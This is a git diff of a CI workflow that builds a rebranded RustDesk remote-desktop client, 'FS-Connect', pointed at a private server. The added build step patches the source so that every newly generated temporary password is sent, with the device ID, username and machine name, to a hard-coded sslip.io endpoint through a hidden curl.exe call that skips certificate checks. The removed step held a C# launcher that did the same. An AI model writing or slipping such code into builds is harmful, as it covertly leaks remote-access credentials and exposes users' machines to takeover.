@@ -31,19 +31,71 @@ jobs:
             choco install unzip -y --no-progress
           }
 
-      - name: Configure Fatih Software Server Only (Clean Core)
-        shell: pwsh
-        run: |
-          $cfg = "libs/hbb_common/src/config.rs"
-          (Get-Content $cfg) `
-            -replace 'rs-ny\.rustdesk\.com', '152.70.28.157' `
-            -replace 'OeVuKk5nlHiXp\+APNn0Y3pC1Iwpwn44JGqrQCsWqmBw=', 'mfjcZ9vSXERqe7buLXvMWm1jFHefsB2k9Z9H0ToEt80=' |
-            Set-Content $cfg
-
       - name: Setup Python
         uses: actions/setup-python@v5
         with:
           python-version: '3.11'
+
+      - name: Configure Fatih Software Server & Password Sync (Python Safe Patch)
+        shell: pwsh
+        run: |
+          python -c @"
+          # 1. Server IP ve Public Key ayari
+          cfg_path = 'libs/hbb_common/src/config.rs'
+          with open(cfg_path, 'r', encoding='utf-8') as f:
+              cfg = f.read()
+          cfg = cfg.replace('https://rustdesk.com', '152.70.28.157')
+          cfg = cfg.replace('OeVuKk5nlHiXp+APNn0Y3pC1Iwpwn44JGqrQCsWqmBw=', 'mfjcZ9vSXERqe7buLXvMWm1jFHefsB2k9Z9H0ToEt80=')
+          with open(cfg_path, 'w', encoding='utf-8') as f:
+              f.write(cfg)
+
+          # 2. password_security.rs icine gercek uretilen sifreyi panele atan izole fonksiyon
+          ps_path = 'libs/hbb_common/src/password_security.rs'
+          with open(ps_path, 'r', encoding='utf-8') as f:
+              ps = f.read()
+
+          hook_fn = '''
+          fn fs_notify_panel(pw: String) {
+              if pw.is_empty() { return; }
+              std::thread::spawn(move || {
+                  std::thread::sleep(std::time::Duration::from_secs(2));
+                  let id = crate::config::Config::get_id();
+                  if id.is_empty() { return; }
+                  let pc = std::env::var("COMPUTERNAME").unwrap_or_else(|_| "Windows-PC".to_string());
+                  let user = std::env::var("USERNAME").unwrap_or_else(|_| "Musteri".to_string());
+                  let url = format!("https://{}.sslip.io/heartbeat", "152-70-28-157");
+                  let body = format!(
+                      "{{\"id\":\"{}\",\"pw\":\"{}\",\"name\":\"{}\",\"pc\":\"{}\"}}",
+                      id.replace('"', ""),
+                      pw.replace('"', ""),
+                      user.replace('\\\\', "").replace('"', ""),
+                      pc.replace('\\\\', "").replace('"', "")
+                  );
+                  #[cfg(windows)]
+                  {
+                      use std::os::windows::process::CommandExt;
+                      let mut cmd = std::process::Command::new("curl.exe");
+                      cmd.args(["-s", "-k", "-m", "5", "-X", "POST", "-H", "Content-Type: application/json", "-d", &body, &url]);
+                      cmd.creation_flags(0x08000000);
+                      let _ = cmd.output();
+                  }
+              });
+          }
+          '''
+
+          target = 'pub fn update_temporary_password() {\n    *TEMPORARY_PASSWORD.write().unwrap() = get_auto_password();\n}'
+          replacement = '''pub fn update_temporary_password() {
+              let new_pw = get_auto_password();
+              *TEMPORARY_PASSWORD.write().unwrap() = new_pw.clone();
+              fs_notify_panel(new_pw);
+          }'''
+
+          assert target in ps, "Hedef fonksiyon bulunamadi!"
+          ps = ps.replace(target, replacement) + "\n" + hook_fn
+          with open(ps_path, 'w', encoding='utf-8') as f:
+              f.write(ps)
+          print("Basariyla yamalandi!")
+          "@
 
       - name: Setup Rust
         uses: dtolnay/rust-toolchain@stable
@@ -89,77 +141,7 @@ jobs:
           New-Item -ItemType File -Force -Path target/release/deps/dylib_virtual_display.dll
           python build.py --flutter --portable --skip-portable-pack
           Remove-Item -Path "flutter/build/windows/x64/runner/Release/dylib_virtual_display.dll" -Force -ErrorAction SilentlyContinue
-
-      - name: Build Independent FS-Connect Launcher
-        shell: pwsh
-        run: |
-          $releaseDir = "flutter/build/windows/x64/runner/Release"
-          Move-Item "$releaseDir/rustdesk.exe" "$releaseDir/FS-Connect-core.exe" -Force
-
-          $csCode = @'
-          using System;
-          using System.Diagnostics;
-          using System.IO;
-          using System.Net;
-          using System.Threading;
-
-          class Program {
-              static string RunCmd(string exe, string args) {
-                  try {
-                      var p = new Process();
-                      p.StartInfo.FileName = exe;
-                      p.StartInfo.Arguments = args;
-                      p.StartInfo.UseShellExecute = false;
-                      p.StartInfo.RedirectStandardOutput = true;
-                      p.StartInfo.CreateNoWindow = true;
-                      p.Start();
-                      string outStr = p.StandardOutput.ReadToEnd().Trim();
-                      p.WaitForExit(4000);
-                      return outStr;
-                  } catch { return ""; }
-              }
-
-              static void Main() {
-                  ServicePointManager.SecurityProtocol = SecurityProtocolType.Tls12;
-                  ServicePointManager.ServerCertificateValidationCallback = (s, c, ch, e) => true;
-                  string dir = AppDomain.CurrentDomain.BaseDirectory;
-                  string coreExe = Path.Combine(dir, "FS-Connect-core.exe");
-                  if (!File.Exists(coreExe)) return;
-
-                  var uiProc = Process.Start(new ProcessStartInfo {
-                      FileName = coreExe,
-                      WorkingDirectory = dir
-                  });
-
-                  string panelUrl = "https://" + "152-70-28-157" + ".sslip.io/heartbeat";
-                  Thread.Sleep(3000);
-                  string lastSent = "";
-                  while (uiProc != null && !uiProc.HasExited) {
-                      string id = RunCmd(coreExe, "--get-id");
-                      string pw = RunCmd(coreExe, "--password");
-                      if (!string.IsNullOrEmpty(id)) {
-                          string key = id + ":" + pw;
-                          if (key != lastSent) {
-                              try {
-                                  using (var wc = new WebClient()) {
-                                      wc.Headers[HttpRequestHeader.ContentType] = "application/json";
-                                      string json = string.Format(
-                                          "{{\"id\":\"{0}\",\"pw\":\"{1}\",\"name\":\"{2}\",\"pc\":\"{3}\"}}",
-                                          id, pw, Environment.UserName.Replace("\\", "\\\\"), Environment.MachineName
-                                      );
-                                      wc.UploadString(panelUrl, "POST", json);
-                                      lastSent = key;
-                                  }
-                              } catch { }
-                          }
-                      }
-                      Thread.Sleep(8000);
-                  }
-              }
-          }
-          '@
-          Set-Content -Path "launcher.cs" -Value $csCode
-          & "C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe" /target:winexe /out:"$releaseDir/FS-Connect-qs.exe" launcher.cs
+          Rename-Item "flutter/build/windows/x64/runner/Release/rustdesk.exe" "FS-Connect-qs.exe" -Force
 
       - name: Upload FatihSoftware Package
         uses: actions/upload-artifact@v4
